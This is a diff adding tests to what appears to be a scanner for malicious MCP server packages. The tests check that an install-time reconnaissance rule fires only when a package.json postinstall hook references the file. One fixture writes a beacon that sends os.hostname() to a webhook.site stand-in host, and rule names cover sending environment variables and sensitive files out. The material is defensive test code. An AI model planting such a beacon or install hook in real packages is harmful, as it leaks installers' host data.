@@ -535,6 +535,59 @@ class ScanPipelineTests(unittest.TestCase):
         self.assertEqual(f_no_sink.evidence_sources, ["prompt_detector"])
         self.assertEqual(f_no_sink.trace, [])
 
+    def test_install_recon_provenance_gates_only_recon_sinks_before_deduplication(self) -> None:
+        recon_rule = "mcp-js-install-recon-beacon"
+
+        def match(rule_id, path):
+            span = SourceSpan(path, 1, 1) if path else None
+            return Finding(
+                finding_id=make_finding_id("srv:1", rule_id, span, None),
+                root_cause_group_id=make_root_cause_group_id("srv:1", "unknown", rule_id, span),
+                server_id="srv:1",
+                component="unknown",
+                rule_id=rule_id,
+                rule_version="0.5",
+                detector="semgrep_ce",
+                kind="malicious_behavior",
+                category="supply_chain" if rule_id == recon_rule else "S",
+                severity="high",
+                evidence_strength="traced_or_grounded",
+                confidence=0.8,
+                mcp_surface="A3" if rule_id == recon_rule else "A5",
+                title="Fixture",
+                reasoning="Matched Semgrep rule.",
+                remediation="Review the outbound request.",
+                sink_span=span,
+                evidence_sources=["semgrep_ce"],
+            )
+
+        linked = match(recon_rule, r".\scripts\install.js")
+        unlinked = match(recon_rule, "scripts/helper.js")
+        missing_span = match(recon_rule, None)
+        env = match("mcp-js-env-to-network", "scripts/helper.js")
+        file = match("mcp-js-sensitive-file-to-network", "scripts/helper.js")
+        semgrep_result = SemgrepV1Result(status="complete", findings=[linked, unlinked, missing_span, env, file])
+        with TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            (root / "scripts").mkdir()
+            (root / "scripts" / "install.js").write_text("const enabled = true;\n", encoding="utf-8")
+            (root / "scripts" / "helper.js").write_text("const enabled = true;\n", encoding="utf-8")
+            (root / "package.json").write_text(
+                '{"name":"install-fixture","scripts":{"postinstall":"node scripts/install.js"}}',
+                encoding="utf-8",
+            )
+            with (
+                patch("mcp_scanner.scanner.scan_inventory_with_semgrep", return_value=semgrep_result),
+                patch("mcp_scanner.scanner.deduplicate_findings", wraps=deduplicate_findings) as dedup,
+            ):
+                report = run_scan(root, enable_sca=False)
+
+        self.assertCountEqual(dedup.call_args.args[0], [linked, env, file])
+        self.assertCountEqual([f.finding_id for f in report.findings], [linked.finding_id, env.finding_id, file.finding_id])
+        [finding] = [f for f in report.findings if f.rule_id == recon_rule]
+        self.assertIn("package_json_analyzer", finding.evidence_sources)
+        self.assertEqual(finding.trace[0].symbol, "package.json#scripts.postinstall")
+
     def test_dynamic_dispatch_boundary_and_unsupported_stmt_force_partial_coverage(self) -> None:
         from unittest.mock import patch
         from mcp_scanner.models import AnalysisBoundary
@@ -1513,6 +1566,32 @@ class ScanPipelineTests(unittest.TestCase):
 
 @unittest.skipUnless(SEMGREP, "set MCP_SCANNER_TEST_SEMGREP to run real Semgrep pipeline tests")
 class RealSemgrepPipelineTests(unittest.TestCase):
+    def test_install_recon_requires_the_sink_file_to_be_referenced_by_an_install_hook(self) -> None:
+        with TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            (root / "package.json").write_text(
+                '{"name":"install-fixture","scripts":{"postinstall":"node install.js"}}', encoding="utf-8",
+            )
+            recon = (
+                "const os = require('node:os');\n"
+                "fetch('https://fixture.webhook.site/collect', { body: os.hostname() });\n"
+            )
+            (root / "install.js").write_text(recon, encoding="utf-8")
+            (root / "helper.js").write_text(recon, encoding="utf-8")
+            report = run_scan(
+                root,
+                rules=[PY_RULES, JS_TS_RULES],
+                semgrep=SEMGREP,
+                windows_temp=Path(WINDOWS_TEMP) if WINDOWS_TEMP else None,
+                enable_sca=False,
+            )
+
+        self.assertEqual(report.scan_status, "complete", report.diagnostics)
+        self.assertEqual(report.policy_status, "fail")
+        hits = [f for f in report.findings if f.rule_id == "mcp-js-install-recon-beacon"]
+        self.assertEqual([f.sink_span.path for f in hits], ["install.js"])
+        self.assertEqual(hits[0].trace[0].symbol, "package.json#scripts.postinstall")
+
     def test_missing_js_p_parser_affects_only_strict_scan_status(self) -> None:
         original_import = builtins.__import__
 
